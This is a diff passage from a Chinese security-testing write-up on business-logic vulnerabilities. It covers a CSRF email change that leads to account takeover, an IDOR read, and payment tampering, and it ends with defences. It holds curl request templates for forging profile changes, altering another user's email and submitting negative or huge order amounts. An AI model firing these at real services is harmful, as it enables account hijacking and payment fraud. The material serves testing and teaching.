+| 输入里有 `'`、`<`、`../` | 输入是合法的邮箱字符串 |
+| 响应里有报错/堆栈 | 响应是 200 + 正常文案 |
+| 版本有 CVE | 依赖是最新版 |
+
+**A04（不安全设计）的定义就是"功能按设计运行，但设计本身错了"。**
+
+### 六个最容易出事的点（这次覆盖了 3 个）
+
+| # | 类型 | 本次证据 |
+|---|---|---|
+| 1 | **越权改资料（CSRF 无 token）** | ✅ 改邮箱成功 |
+| 2 | **短信/邮件轰炸** | 无环境 |
+| 3 | **支付金额篡改** | 无环境 |
+| 4 | **优惠券/积分并发** | 无环境 |
+| 5 | **IDOR 越权读** | ✅ `api.php?id=3` 读到 admin |
+| 6 | **密码重置逻辑** | 部分（改邮箱是重置链第一环） |
+
+### 为什么"改邮箱"等于"接管账号"
+
+```text
+1. 改掉受害者邮箱（本次实测）
+2. 触发"忘记密码"
+3. 重置链接发到攻击者邮箱
+4. 改密码
+5. 登录
+```
+
+**第 1 步是唯一需要漏洞的地方，后面四步都是"正常功能"。**
+
+**所以评估时，凡是可以改"找回凭据"的接口，安全等级要按密码来算。**
+
+### 判据：怎么确认是逻辑漏洞
+
+```bash
+# 1. 不带任何 token 发请求，看是否生效
+curl -X POST .../profile.php -d "email=x@y.com"
+
+# 2. 换一个用户身份，看是否能改别人的
+curl -X POST .../profile.php -d "email=x@y.com&user_id=2"
+
+# 3. 把金额/数量改成负数或超大值
+curl -X POST .../order -d "amount=-1&qty=999999"
+```
+
+**三条里任何一条返回 200 且数据真的变了，就是逻辑漏洞。**
+
+### 防御
+
+| 措施 | 针对 |
+|---|---|
+| **CSRF Token（每表单一个）** | 第 1 条 |
+| **对象级授权（`WHERE owner_id=?`）** | 第 2 条 |
+| **服务端重算金额** | 第 3 条 |
+| **敏感操作二次验证** | 改邮箱/改密码 |
+
+**第三条最常被忽略**：**前端传什么就信什么，是逻辑漏洞的通用成因。**
 
 
 ---
